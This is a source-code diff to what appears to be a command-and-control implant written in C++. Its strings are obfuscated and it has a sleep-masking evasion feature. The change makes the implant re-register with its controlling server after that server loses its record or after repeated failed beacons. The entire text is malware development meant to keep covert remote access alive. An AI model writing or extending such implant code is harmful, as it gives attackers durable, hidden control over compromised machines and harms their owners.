@@ -244,7 +244,8 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
     return false;
 }
 
-bool sendBeacon(AgentConfig &cfg) {
+bool sendBeacon(AgentConfig &cfg, bool &unknown) {
+        unknown = false;
         Json j;
     j[MyString(AY_OBFUSCATE("action"))] = MyString(AY_OBFUSCATE("beacon"));
     j[MyString(AY_OBFUSCATE("id"))]     = cfg.AgentID;
@@ -276,6 +277,7 @@ bool sendBeacon(AgentConfig &cfg) {
         MyString status = reply.value(MyString(AY_OBFUSCATE("status")), MyString(""));
 
         if (reply.value(MyString(AY_OBFUSCATE("status")), MyString("")) == MyString(AY_OBFUSCATE("unknown"))) {
+                        unknown = true;
                         return false;
         }
 
@@ -351,10 +353,39 @@ void BeaconLoop(AgentConfig &cfg) {
         useFoliage = sleepReady && img.base && img.size;
     }
 
+    int consecutive_failures = 0;
+
     while (IsRunning()) {
-        bool ok = sendBeacon(cfg);
+        bool unknown = false;
+        bool ok = sendBeacon(cfg, unknown);
+
+        if (unknown && IsRunning()) {
+            /* S3/B6: server says our DB record is missing (fresh DB /
+             * clearDB). Re-register instead of backing off forever. */
+            TargetInfo info = {};
+            MyString id = RegisterAgent(info, cfg);
+            if (!id.empty()) {
+                ok = true;
+            }
+        }
+
+        if (!ok) {
+            consecutive_failures++;
+
+            /* B6 fallback: also recover from an old server / 404 with an
+             * empty body by retrying registration after 3 failed beacons. */
+            if (consecutive_failures >= 3 && IsRunning()) {
+                TargetInfo info = {};
+                MyString id = RegisterAgent(info, cfg);
+                if (!id.empty()) {
+                    ok = true;
+                    consecutive_failures = 0;
+                }
+            }
+        }
 
         if (ok) {
+            consecutive_failures = 0;
             current_delay = BASE_DELAY_MS;
         } else {
             current_delay = ClampIntLocal(current_delay * 2, BASE_DELAY_MS, MAX_DELAY_MS);
